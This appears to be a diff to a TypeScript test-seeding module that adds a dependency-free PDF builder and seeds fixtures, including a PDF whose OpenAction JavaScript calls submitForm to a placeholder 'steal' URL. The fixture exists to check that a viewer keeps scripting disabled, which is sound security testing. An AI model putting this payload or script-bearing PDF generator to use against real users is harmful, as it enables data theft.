@@ -90,6 +90,34 @@ export function makePng(width: number, height: number, rgb: [number, number, num
   ]);
 }
 
+/**
+ * Builds a one-page PDF with a line of text, without dependencies. `openActionJs` adds a document-level
+ * JavaScript OpenAction: the AC-05 hostile PDF fixture, which must never run (PDF.js scripting stays off).
+ */
+export function makePdf(text: string, openActionJs?: string): Buffer {
+  const esc = (t: string) => t.replace(/[\\()]/g, (c) => "\\" + c);
+  const content = `BT /F1 18 Tf 24 72 Td (${esc(text)}) Tj ET`;
+  const objects = [
+    `<< /Type /Catalog /Pages 2 0 R${openActionJs ? " /OpenAction 5 0 R" : ""} >>`,
+    "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+    "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 360 144] /Contents 4 0 R /Resources << /Font << /F1 6 0 R >> >> >>",
+    `<< /Length ${content.length} >>\nstream\n${content}\nendstream`,
+    `<< /S /JavaScript /JS (${esc(openActionJs ?? "")}) >>`,
+    "<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>",
+  ];
+  let out = "%PDF-1.4\n";
+  const offsets: number[] = [];
+  objects.forEach((body, i) => {
+    offsets.push(Buffer.byteLength(out, "latin1"));
+    out += `${i + 1} 0 obj\n${body}\nendobj\n`;
+  });
+  const xref = Buffer.byteLength(out, "latin1");
+  out += `xref\n0 ${objects.length + 1}\n0000000000 65535 f \n`;
+  out += offsets.map((o) => `${String(o).padStart(10, "0")} 00000 n \n`).join("");
+  out += `trailer\n<< /Size ${objects.length + 1} /Root 1 0 R >>\nstartxref\n${xref}\n%%EOF\n`;
+  return Buffer.from(out, "latin1");
+}
+
 export interface SeedIds {
   researcher: string;
   outsider: string;
@@ -110,6 +138,9 @@ export function seed(store: Store): SeedIds {
   store.writeFile(researcher, ap6, "/figures/chart.png", makePng(64, 40, [79, 124, 172]));
   // HTML disguised as a PNG: sniffing must refuse to treat it as an image (AC-05).
   store.writeFile(researcher, ap6, "/figures/disguised.png", Buffer.from(HOSTILE_HTML));
+  store.writeFile(researcher, ap6, "/reports/summary.pdf", makePdf("Synthetic underfill summary"));
+  // A PDF whose OpenAction runs JavaScript (AC-05): PDF.js renders it with scripting disabled.
+  store.writeFile(researcher, ap6, "/reports/hostile.pdf", makePdf("Hostile PDF fixture", `app.alert('${XSS_MARKER}'); this.submitForm('https://example.invalid/steal');`));
 
   // A workbench the researcher is NOT a member of (AC-01 / AC-17 negative cases).
   const ap3 = store.createWorkbench(outsider, "CoWoS-AP3").id;
